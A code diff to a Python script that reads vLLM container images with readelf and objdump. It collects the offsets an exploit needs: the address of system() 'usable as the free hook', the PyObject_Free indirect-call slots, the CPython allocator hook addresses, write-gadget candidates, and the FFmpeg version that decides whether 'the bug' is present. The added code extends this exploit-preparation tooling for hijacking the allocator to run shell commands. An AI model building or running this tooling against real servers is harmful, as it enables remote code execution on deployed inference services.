@@ -4,7 +4,7 @@
 Read-only: runs readelf/nm/objdump inside the image, never starts the server.
 
 Usage:
-    python3 offsets.py vllm/vllm-openai-cpu:v0.34.0
+    python3 offsets.py vllm/vllm-openai-cpu:v0.35.0
     python3 offsets.py vllm/vllm-openai:latest --platform linux/amd64
 
 Prints, for the interpreter the server actually runs:
@@ -14,6 +14,8 @@ Prints, for the interpreter the server actually runs:
         ctx slot   (rdi source = the string passed to the free hook)
         free slot  (the indirect call target)
   * system() address usable as the free hook
+  * A0 = _PyRuntime.mem.ctx and the mem/obj allocator hooks (MEM_*) around it
+  * X1/W1 candidates: .data qwords pointing at a zero .bss qword
   * allocator in use (tcmalloc vs glibc) -- decides the free-list geometry
   * cv2 / bundled FFmpeg version -- decides whether the bug is present
 """
@@ -63,6 +65,51 @@ echo "---DISPATCH"
 objdump -d --disassemble=PyObject_Free "$REAL" 2>/dev/null | head -40
 """
 
+
+PYPROBE = r"""
+cat > /tmp/_hooks.py <<'PYEOF'
+import subprocess, os, re, struct, sys
+py = os.path.realpath(sys.executable)
+d = open(py, 'rb').read()
+out = subprocess.check_output(['readelf', '-S', '-W', py], text=True)
+secs = []
+for line in out.splitlines():
+    m = re.match(r'\s*\[\s*\d+\]\s+(\S+)\s+(\S+)\s+([0-9a-f]+)\s+([0-9a-f]+)\s+([0-9a-f]+)\s+\S*\s*(\S*)\s', line)
+    if m:
+        secs.append((m.group(1), int(m.group(3), 16), int(m.group(4), 16), int(m.group(5), 16), m.group(6)))
+def rd(va, n=8):
+    for name, a, o, s, fl in secs:
+        if a <= va and va + n <= a + s:
+            return d[o + (va - a):o + (va - a) + n]
+    return None
+ctx = int(sys.argv[1], 0); free = int(sys.argv[2], 0)
+a0 = ctx - 0x28
+print('A0=%#x' % a0)
+names = ['mem.ctx','mem.malloc','mem.calloc','mem.realloc','mem.free',
+         'obj.ctx','obj.malloc','obj.calloc','obj.realloc','obj.free']
+for i, n in enumerate(names):
+    b = rd(a0 + 8 * i, 8)
+    if b:
+        print('%s=%#x' % (n, struct.unpack('<Q', b)[0]))
+byname = {s[0]: s for s in secs}
+bss = [(s[1], s[1] + s[3]) for s in secs if s[0] == '.bss']
+for sname in ('.data',):
+    if sname not in byname:
+        continue
+    _, sa, so, ss, _ = byname[sname]
+    data = d[so:so + ss]
+    cnt = 0
+    for i in range(0, len(data) - 7, 8):
+        v = struct.unpack('<Q', data[i:i + 8])[0]
+        if any(lo <= v < hi for lo, hi in bss) and rd(v, 8) == b'\x00' * 8:
+            print('X1=%#x W1=%#x' % (sa + i, v))
+            cnt += 1
+            if cnt >= 8:
+                break
+PYEOF
+PY=/opt/venv/bin/python3; [ -x "$PY" ] || PY=$(command -v python3)
+"$PY" /tmp/_hooks.py __CTX__ __FREE__
+"""
 
 def parse(sym_name, text):
     m = re.search(r"^([0-9a-f]+)\s+\S+\s+" + sym_name + r"$", text, re.M)
@@ -149,6 +196,22 @@ def main():
 
     if system is not None:
         print(ROW.format("system (free hook)", hex(system) + ("" if not pie or not runtime else " (module offset)")))
+
+    if ctx and freeslot and runtime and not pie:
+        hout = sh(image, platform, PYPROBE.replace("__CTX__", hex(ctx)).replace("__FREE__", hex(freeslot)))
+        vals = {}
+        for line in hout.splitlines():
+            mm = re.match(r"^([A-Za-z0-9_.]+)=(0x[0-9a-f]+)$", line.strip())
+            if mm:
+                vals[mm.group(1)] = int(mm.group(2), 16)
+        if "A0" in vals:
+            print(ROW.format("A0 (mem.ctx)", hex(vals["A0"])))
+        for k in ("mem.malloc", "mem.calloc", "mem.realloc", "mem.free"):
+            if k in vals:
+                print(ROW.format(k, hex(vals[k])))
+        cands = re.findall(r"^X1=(0x[0-9a-f]+) W1=(0x[0-9a-f]+)$", hout, re.M)
+        for x, w in cands[:4]:
+            print(ROW.format("X1/W1 candidate", "%s -> %s" % (x, w)))
     print("\n--- raw PyObject_Free ---")
     print(out.split("---DISPATCH", 1)[1].strip()[:1200])
 
